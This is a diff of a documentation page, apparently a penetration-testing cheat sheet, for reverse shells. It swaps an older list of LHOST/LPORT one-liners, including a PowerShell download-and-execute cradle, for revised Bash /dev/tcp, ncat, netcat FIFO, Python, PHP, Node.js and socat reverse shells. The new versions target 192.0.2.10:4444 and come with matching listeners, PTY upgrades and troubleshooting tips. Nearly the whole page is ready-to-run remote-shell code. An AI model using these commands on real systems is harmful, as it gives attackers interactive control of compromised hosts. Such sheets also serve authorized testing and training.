@@ -1,8 +1,7 @@
 ---
 title: Reverse Shells
 description: >-
-  Outbound shell connection commands for common Unix, Windows, and scripting
-  environments.
+  Outbound shell connections with matched listeners, runtime requirements, and terminal handling for Unix and Windows.
 icon: route
 layout:
   width: default
@@ -28,267 +27,214 @@ layout:
 
 # Reverse Shells
 
-## Reverse Shell Commands — Cheat Sheet
+## Reverse Shells — Cheat Sheet
 
 {% hint style="info" %}
-**What is a reverse shell?**
+**What is a Reverse Shell?**
 
-A reverse shell makes the remote host initiate a connection to a listening machine and attaches a command interpreter to that connection. Availability depends on installed runtimes, shell features, and egress rules.
+A reverse shell starts an outbound connection from a host and carries a command interpreter over that connection. The receiving listener must use the same transport and port. A plain socket usually provides a byte stream, not a full terminal with job control.
 {% endhint %}
 
+Use the listener commands on the receiving machine and the connection commands on the connecting host. Replace `192.0.2.10` with the receiver's reachable address; port `4444` must be reachable through the network and host firewall. These examples require an available local interpreter or executable; they do not create an initial execution primitive.
+
 <details open>
 
-<summary>Bash</summary>
+<summary>Listener Setup</summary>
 
-{% code title="Interactive TCP shell" overflow="wrap" %}
+{% code title="Receive a plain TCP connection with Ncat" overflow="wrap" %}
 ```bash
-bash -i >& /dev/tcp/LHOST/LPORT 0>&1
+ncat -l -v 4444
 ```
 {% endcode %}
 
-{% code title="Bash command wrapper" overflow="wrap" %}
+{% code title="Receive a plain TCP connection with netcat" overflow="wrap" %}
 ```bash
-bash -c "bash -i >& /dev/tcp/LHOST/LPORT 0>&1"
+nc -lvnp 4444
 ```
 {% endcode %}
 
-{% code title="File descriptor channel" overflow="wrap" %}
+Netcat options differ between implementations. The second example uses the common OpenBSD/traditional syntax; prefer Ncat when consistent options across platforms matter.
+
+{% code title="Receive a TLS connection with Ncat" overflow="wrap" %}
 ```bash
-0<&196;exec 196<>/dev/tcp/LHOST/LPORT; sh <&196 >&196 2>&196
+ncat --ssl -l -v 4444
 ```
 {% endcode %}
 
-{% code title="Login shell over TCP" overflow="wrap" %}
-```bash
-/bin/bash -l > /dev/tcp/LHOST/LPORT 0<&1 2>&1
-```
-{% endcode %}
-
-{% code title="Read-loop connection" overflow="wrap" %}
-```bash
-exec 5<>/dev/tcp/LHOST/LPORT;cat <&5 | while read line; do $line 2>&5 >&5; done
-```
-{% endcode %}
-
-</details>
-<details open>
-
-<summary>Python</summary>
-
-{% code title="Python socket shell" overflow="wrap" %}
-```python
-python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("LHOST",LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
-```
-{% endcode %}
-
-{% code title="Python 3 socket shell" overflow="wrap" %}
-```python
-python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("LHOST",LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
-```
-{% endcode %}
-
-{% code title="Python 3 PTY shell" overflow="wrap" %}
-```python
-python3 -c 'import os,pty,socket;s=socket.socket();s.connect(("LHOST",LPORT));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn("/bin/bash")'
-```
-{% endcode %}
-
-{% code title="Python 3 with environment variables" overflow="wrap" %}
-```bash
-export RHOST="LHOST";export RPORT=LPORT;python3 -c 'import sys,socket,os,pty;s=socket.socket();s.connect((os.getenv("RHOST"),int(os.getenv("RPORT"))));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("/bin/bash")'
-```
-{% endcode %}
+Pair this listener only with a TLS client. Without explicit certificate files, Ncat creates a temporary certificate. `--ssl` alone encrypts the connection but does not authenticate the server; verification requires `--ssl-verify` and an appropriate trust configuration.
 
 </details>
 
 <details open>
 
-<summary>PHP</summary>
+<summary>Bash Connections</summary>
 
-{% code title="PHP exec channel" overflow="wrap" %}
-```php
-php -r '$sock=fsockopen("LHOST",LPORT);exec("/bin/sh -i <&3 >&3 2>&3");'
+{% code title="Interactive Bash over a TCP redirection" overflow="wrap" %}
+```bash
+bash -c 'bash -i >& /dev/tcp/192.0.2.10/4444 0>&1'
 ```
 {% endcode %}
 
-{% code title="PHP proc_open channel" overflow="wrap" %}
-```php
-php -r '$sock=fsockopen("LHOST",LPORT);$proc=proc_open("/bin/sh -i",array(0=>$sock,1=>$sock,2=>$sock),$pipes);'
+{% code title="Connect through an explicit file descriptor" overflow="wrap" %}
+```bash
+bash -c 'exec 3<>/dev/tcp/192.0.2.10/4444; /bin/sh <&3 >&3 2>&3'
 ```
 {% endcode %}
 
-{% code title="PHP shell_exec channel" overflow="wrap" %}
-```php
-php -r '$sock=fsockopen("LHOST",LPORT);shell_exec("/bin/sh -i <&3 >&3 2>&3");'
-```
-{% endcode %}
-
-{% code title="PHP passthru channel" overflow="wrap" %}
-```php
-php -r '$sock=fsockopen("LHOST",LPORT);passthru("/bin/sh -i <&3 >&3 2>&3");'
-```
-{% endcode %}
-
-{% code title="PHP system channel" overflow="wrap" %}
-```php
-php -r '$sock=fsockopen("LHOST",LPORT);system("/bin/sh -i <&3 >&3 2>&3");'
-```
-{% endcode %}
+`/dev/tcp` is a Bash redirection feature, not a normal filesystem device. These commands require a Bash build with network redirections; running them directly under `sh` or `dash` is not equivalent.
 
 </details>
 
 <details open>
 
-<summary>Netcat and Ncat</summary>
+<summary>Ncat and Netcat Connections</summary>
 
-{% code title="Netcat exec flag" overflow="wrap" %}
+{% code title="Attach a Unix shell with Ncat" overflow="wrap" %}
 ```bash
-nc -e /bin/sh LHOST LPORT
+ncat 192.0.2.10 4444 --sh-exec '/bin/sh -i 2>&1'
 ```
 {% endcode %}
 
-{% code title="Netcat Bash exec flag" overflow="wrap" %}
-```bash
-nc -e /bin/bash LHOST LPORT
-```
-{% endcode %}
-
-{% code title="Netcat command flag" overflow="wrap" %}
-```bash
-nc -c bash LHOST LPORT
-```
-{% endcode %}
-
-{% code title="FIFO shell without exec support" overflow="wrap" %}
-```bash
-rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc LHOST LPORT >/tmp/f
-```
-{% endcode %}
-
-{% code title="FIFO Bash shell" overflow="wrap" %}
-```bash
-rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc LHOST LPORT >/tmp/f
-```
-{% endcode %}
-
-{% code title="Ncat Bash exec" overflow="wrap" %}
-```bash
-ncat LHOST LPORT -e /bin/bash
-```
-{% endcode %}
-
-{% code title="TLS Ncat Bash exec" overflow="wrap" %}
-```bash
-ncat --ssl LHOST LPORT -e /bin/bash
-```
-{% endcode %}
-
-</details>
-
-<details open>
-
-<summary>PowerShell</summary>
-
-{% code title="Interactive TCP client" overflow="wrap" %}
+{% code title="Attach a Windows command prompt with Ncat" overflow="wrap" %}
 ```powershell
-powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('LHOST',LPORT);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+ncat.exe 192.0.2.10 4444 --exec cmd.exe
 ```
 {% endcode %}
 
-{% code title="Download and invoke a script" overflow="wrap" %}
-```powershell
-powershell IEX(New-Object Net.WebClient).DownloadString('http://LHOST/shell.ps1')
+{% code title="Connect a Unix shell to the TLS listener" overflow="wrap" %}
+```bash
+ncat --ssl 192.0.2.10 4444 --sh-exec '/bin/sh -i 2>&1'
 ```
 {% endcode %}
 
-{% code title="Encoded PowerShell command" overflow="wrap" %}
-```powershell
-powershell -enc <Base64EncodedCommand>
+{% code title="Traditional netcat with executable support" overflow="wrap" %}
+```bash
+nc -e /bin/sh 192.0.2.10 4444
 ```
 {% endcode %}
+
+`nc -e` requires an implementation that exposes executable support; OpenBSD netcat does not. Ncat's `--exec` and `--sh-exec` are separate, explicitly supported options.
+
+{% code title="Use a private FIFO when netcat lacks executable support" overflow="wrap" %}
+```bash
+shell_dir=$(mktemp -d) || exit 1
+mkfifo "$shell_dir/io" || exit 1
+cat "$shell_dir/io" | /bin/sh -i 2>&1 | nc 192.0.2.10 4444 > "$shell_dir/io"
+```
+{% endcode %}
+
+This creates a new temporary directory rather than overwriting a shared FIFO path. After the pipeline stops, the directory and FIFO remain available for explicit cleanup.
 
 </details>
 
 <details open>
 
-<summary>Perl and Ruby</summary>
+<summary>Scripting Runtimes</summary>
 
-{% code title="Perl Socket module" overflow="wrap" %}
-```perl
-perl -e 'use Socket;$i="LHOST";$p=LPORT;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
-```
-{% endcode %}
-
-{% code title="Perl IO socket" overflow="wrap" %}
-```perl
-perl -MIO -e '$p=fork;exit,if($p);$c=new IO::Socket::INET(PeerAddr,"LHOST:LPORT");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'
-```
-{% endcode %}
-
-{% code title="Ruby socket execution" overflow="wrap" %}
-```ruby
-ruby -rsocket -e'f=TCPSocket.open("LHOST",LPORT).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
-```
-{% endcode %}
-
-{% code title="Ruby forked loop" overflow="wrap" %}
-```ruby
-ruby -rsocket -e 'exit if fork;c=TCPSocket.new("LHOST",LPORT);loop{c.gets.chomp!;(exit! if $_=="exit");IO.popen($_,"r"){|io|c.print io.read}}'
-```
-{% endcode %}
-
-</details>
-
-<details open>
-
-<summary>Socat and Other Runtimes</summary>
-
-{% code title="Socat interactive Bash PTY" overflow="wrap" %}
+{% code title="Python socket with a shell subprocess" overflow="wrap" %}
 ```bash
-socat exec:"bash -li",pty,stderr,setsid,sigint,sane tcp:LHOST:LPORT
+python3 -c 'import os,socket,subprocess; s=socket.create_connection(("192.0.2.10",4444)); [os.dup2(s.fileno(),fd) for fd in (0,1,2)]; subprocess.call(["/bin/sh","-i"])'
 ```
 {% endcode %}
 
-{% code title="Socat sh PTY" overflow="wrap" %}
+{% code title="Python socket with a Unix pseudo-terminal" overflow="wrap" %}
+```python
+import os
+import pty
+import socket
+
+with socket.create_connection(("192.0.2.10", 4444)) as connection:
+    for descriptor in (0, 1, 2):
+        os.dup2(connection.fileno(), descriptor)
+    pty.spawn(["/bin/bash", "-i"])
+```
+{% endcode %}
+
+Both Python examples require Unix-style file descriptors and a local shell. The second allocates a PTY on the connecting host; the receiving terminal still needs suitable local settings for a fully interactive session.
+
+{% code title="PHP shell using actual socket descriptors" overflow="wrap" %}
 ```bash
-socat tcp-connect:LHOST:LPORT exec:/bin/sh,pty,stderr,setsid,sigint,sane
+php -r '$s=stream_socket_client("tcp://192.0.2.10:4444",$errno,$errstr,10); if (!$s) { exit(1); } $p=proc_open("/bin/sh -i",[0=>$s,1=>$s,2=>$s],$pipes); if (is_resource($p)) { proc_close($p); } fclose($s);'
 ```
 {% endcode %}
 
-{% code title="Socat Bash PTY" overflow="wrap" %}
-```bash
-socat tcp-connect:LHOST:LPORT exec:"bash -li",pty,stderr,setsid,sigint,sane
-```
-{% endcode %}
+This requires PHP CLI, a Unix shell, and an enabled `proc_open` function. It passes the socket resource directly rather than assuming that its operating-system descriptor is `3`.
 
-{% code title="Lua socket shell" overflow="wrap" %}
-```lua
-lua -e "require('socket');require('os');t=socket.tcp();t:connect('LHOST','LPORT');os.execute('/bin/sh -i <&3 >&3 2>&3');"
-```
-{% endcode %}
-
-{% code title="AWK network loop" overflow="wrap" %}
-```awk
-awk 'BEGIN {s = "/inet/tcp/0/LHOST/LPORT"; while(42) { do{ printf "shell>" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != "exit") close(s); }}' /dev/null
-```
-{% endcode %}
-
-{% code title="Node.js Netcat child process" overflow="wrap" %}
+{% code title="Node.js stream connection to a Unix shell" overflow="wrap" %}
 ```javascript
-require('child_process').exec('nc -e /bin/sh LHOST LPORT')
+const net = require('node:net');
+const { spawn } = require('node:child_process');
+const connection = net.createConnection({ host: '192.0.2.10', port: 4444 });
+let shell;
+connection.on('connect', () => {
+  shell = spawn('/bin/sh', ['-i']);
+  connection.pipe(shell.stdin);
+  shell.stdout.pipe(connection);
+  shell.stderr.pipe(connection);
+  shell.on('error', () => connection.destroy());
+  shell.on('close', () => connection.end());
+});
+connection.on('error', () => connection.destroy());
+connection.on('close', () => { if (shell) shell.kill(); });
 ```
 {% endcode %}
 
-{% code title="Node.js socket piping" overflow="wrap" %}
-```javascript
-(function(){var net=require('net'),cp=require('child_process'),sh=cp.spawn('/bin/sh',[]);var client=new net.Socket();client.connect(LPORT,'LHOST',function(){client.pipe(sh.stdin);sh.stdout.pipe(client);sh.stderr.pipe(client);});return /a/;})()
+Run this as a CommonJS script, for example `node reverse.cjs`. It requires Node.js and `/bin/sh`; it provides stream I/O rather than a PTY.
+
+</details>
+
+<details open>
+
+<summary>Socat and Terminal Handling</summary>
+
+{% code title="Plain TCP listener with standard input and output" overflow="wrap" %}
+```bash
+socat TCP-LISTEN:4444,reuseaddr STDIO
 ```
 {% endcode %}
 
-{% code title="Groovy process bridge" overflow="wrap" %}
-```groovy
-groovy -e 'String host="LHOST";int port=LPORT;String cmd="/bin/bash";Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(),si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try{p.exitValue();break}catch(Exception e){}};p.destroy();s.close();'
+{% code title="Interactive terminal listener" overflow="wrap" %}
+```bash
+socat FILE:"$(tty)",raw,echo=0 TCP-LISTEN:4444,reuseaddr
 ```
 {% endcode %}
+
+{% code title="Connect Bash through a pseudo-terminal" overflow="wrap" %}
+```bash
+socat TCP:192.0.2.10:4444 EXEC:'/bin/bash -li',pty,stderr,setsid,sigint,sane
+```
+{% endcode %}
+
+Use the interactive listener from a real Unix terminal, not a background job or non-interactive pipe. The connection example requires Socat and Bash on the connecting host. If interrupted raw-mode handling leaves the receiving terminal unusable, type `reset` or run `stty sane` from that terminal.
+
+{% code title="Allocate a PTY inside an existing Unix shell" overflow="wrap" %}
+```bash
+python3 -c 'import pty; pty.spawn(["/bin/bash","-i"])'
+```
+{% endcode %}
+
+This upgrades only the remote side of an existing session. Local echo, terminal dimensions, and signal forwarding are separate concerns; a PTY does not add transport encryption.
+
+</details>
+
+<details open>
+
+<summary>Connection Troubleshooting</summary>
+
+{% code title="Check whether the receiver is reachable" overflow="wrap" %}
+```bash
+nc -vz 192.0.2.10 4444
+```
+{% endcode %}
+
+A connectivity probe can consume a one-shot listener. Restart that listener before opening the actual shell connection.
+
+{% code title="Inspect the listening socket on Linux" overflow="wrap" %}
+```bash
+ss -ltnp 'sport = :4444'
+```
+{% endcode %}
+
+If no connection arrives, check the receiver address, listener bind address, routing, NAT, and outbound firewall rules. If a connection opens but the shell fails, check executable paths, runtime availability, and whether the client and listener both use plain TCP or both use TLS.
 
 </details>
